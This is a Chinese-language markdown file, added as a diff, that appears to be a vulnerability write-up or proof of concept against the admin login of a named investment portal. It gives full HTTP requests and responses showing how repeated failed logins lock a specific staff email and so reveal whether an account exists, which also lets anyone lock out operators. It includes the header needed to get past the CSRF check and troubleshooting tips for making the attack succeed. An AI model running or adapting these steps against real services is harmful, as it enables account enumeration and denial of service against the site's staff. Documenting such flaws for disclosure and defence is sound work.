@@ -1,0 +1,52 @@
+# EX5 Invest portal 登录账号存在性 oracle + 账号锁定 DoS
+
+入口：https://portal.ex5.com/api/admin/v1/auth/login
+前置：无需凭据；所有请求带 `X-Requested-With: ex5i`（缺则 403 csrf_failed）
+
+## 基线：不存在的邮箱（恒 401）
+```
+POST /api/admin/v1/auth/login HTTP/2
+Host: portal.ex5.com
+Content-Type: application/json
+X-Requested-With: ex5i
+Accept: application/json
+
+{"email":"zzq18865_nonexist@fldubai.com","password":"x"}
+```
+响应：
+```
+HTTP 401
+{"error":{"code":"invalid_credentials","message":"e-mail or password is incorrect"}}
+```
+
+## 目标：真实 staff 账号（连续失败后 423）
+```
+POST /api/admin/v1/auth/login HTTP/2
+Host: portal.ex5.com
+Content-Type: application/json
+X-Requested-With: ex5i
+
+{"email":"info@ex5.com","password":"<wrong>"}
+（连续失败若干次后）
+```
+响应（前几发 401 invalid_credentials → 触发锁定后）：
+```
+HTTP 423
+{"error":{"code":"account_locked","message":"..."}}
+```
+
+## 判据
+- 401 invalid_credentials = 邮箱不存在
+- 423 account_locked     = 邮箱存在（有效 admin staff）且已被锁
+- 仅在「已触发锁定」后可稳定区分；干净态下无稳定 401/耗时差分
+- 该接口无 CAPTCHA、无渐进延迟 → 任意人可对已知 operator 邮箱连续错误登录将其锁定（账号锁定 DoS）
+
+## 辅助基线
+```
+GET /api/admin/v1/me   （匿名）
+→ 401 unauthenticated
+```
+
+## 常见失败原因
+- 忘带 `X-Requested-With: ex5i` → 全部 403 csrf_failed
+- 干净态（未打到锁定）误以为无差分 → 需先连续失败触发 423 才显现
